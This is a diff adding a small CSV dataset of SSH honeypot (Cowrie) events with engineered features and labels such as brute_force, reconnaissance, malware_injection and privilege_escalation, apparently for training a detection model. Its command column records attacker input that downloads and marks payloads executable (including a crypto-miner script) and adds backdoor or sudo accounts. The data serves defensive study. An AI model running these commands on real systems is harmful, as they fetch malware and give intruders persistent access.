@@ -1,0 +1,23 @@
+timestamp,eventid,src_ip,src_port,dst_port,session,username,password,input,command,hour,day_of_week,is_weekend,input_length,message_length,src_ip_encoded,username_encoded,eventid_encoded,has_input,has_command,is_root_user,is_common_user,src_port_category,dst_port_category,attack_type
+2024-01-15T08:30:00,cowrie.login.failed,185.159.128.23,54321,22,session_1001,root,123456,,,8,0,0,0,0,23,1,0,0,0,1,0,dynamic,system,brute_force
+2024-01-15T08:31:00,cowrie.login.failed,185.159.128.23,54322,22,session_1002,admin,password,,,8,0,0,0,0,23,2,0,0,0,0,1,dynamic,system,brute_force
+2024-01-15T08:32:00,cowrie.login.failed,45.95.147.45,51234,22,session_1003,root,admin,,,8,0,0,0,0,45,1,0,0,0,1,0,dynamic,system,brute_force
+2024-01-15T09:15:00,cowrie.command.input,91.240.118.67,49876,22,session_2001,root,,ls -la,ls,9,0,0,7,7,67,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-15T09:16:00,cowrie.command.input,91.240.118.67,49877,22,session_2001,root,,ps aux,ps,9,0,0,6,6,67,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-15T10:20:00,cowrie.command.input,193.142.146.89,45678,22,session_3001,root,,wget http://malicious.com/payload.sh,wget,10,0,0,41,41,89,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-15T10:21:00,cowrie.command.input,193.142.146.89,45679,22,session_3001,root,,chmod +x payload.sh,chmod,10,0,0,18,18,89,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-15T11:30:00,cowrie.command.input,45.137.155.12,54321,22,session_4001,root,,sudo su -,sudo,11,0,0,9,9,12,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-15T11:31:00,cowrie.command.input,45.137.155.12,54322,22,session_4001,root,,passwd root,passwd,11,0,0,11,11,12,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-15T12:00:00,cowrie.session.connect,192.168.1.50,51234,22,session_5001,,,,,,12,0,0,0,0,50,0,2,0,0,0,0,dynamic,system,normal
+2024-01-15T14:22:00,cowrie.login.failed,185.202.1.33,49876,22,session_1004,user,qwerty,,,14,0,0,0,0,33,3,0,0,0,0,1,dynamic,system,brute_force
+2024-01-15T14:23:00,cowrie.login.failed,185.202.1.33,49877,22,session_1005,test,12345,,,14,0,0,0,0,33,4,0,0,0,0,1,dynamic,system,brute_force
+2024-01-15T15:45:00,cowrie.command.input,45.142.214.78,45678,22,session_2002,root,,uname -a,uname,15,0,0,9,9,78,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-15T15:46:00,cowrie.command.input,45.142.214.78,45679,22,session_2002,root,,whoami,whoami,15,0,0,6,6,78,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-15T16:30:00,cowrie.command.input,91.229.77.55,54321,22,session_3002,root,,curl -o /tmp/backdoor http://evil.org/script.sh,curl,16,0,0,52,52,55,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-15T17:15:00,cowrie.command.input,91.243.82.90,51234,22,session_4002,root,,useradd attacker,useradd,17,0,0,15,15,90,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-15T18:00:00,cowrie.session.connect,10.0.0.25,49876,22,session_5002,,,,,,18,0,0,0,0,25,0,2,0,0,0,0,dynamic,system,normal
+2024-01-15T19:20:00,cowrie.login.failed,185.159.128.47,45678,22,session_1006,guest,pass,,,19,0,0,0,0,47,5,0,0,0,0,1,dynamic,system,brute_force
+2024-01-15T20:10:00,cowrie.command.input,45.95.147.82,54321,22,session_2003,root,,ifconfig,ifconfig,20,0,0,8,8,82,1,1,1,1,1,0,dynamic,system,reconnaissance
+2024-01-15T21:05:00,cowrie.command.input,193.142.146.15,49876,22,session_3003,root,,wget http://45.95.147.1/xmr.sh && chmod +x xmr.sh,wget,21,0,0,52,52,15,1,1,1,1,1,0,dynamic,system,malware_injection
+2024-01-15T22:30:00,cowrie.command.input,45.137.155.88,45678,22,session_4003,root,,usermod -aG sudo test,usermod,22,0,0,24,24,88,1,1,1,1,1,0,dynamic,system,privilege_escalation
+2024-01-15T23:15:00,cowrie.session.connect,192.168.1.100,54321,22,session_5003,,,,,,23,0,0,0,0,100,0,2,0,0,0,0,dynamic,system,normal
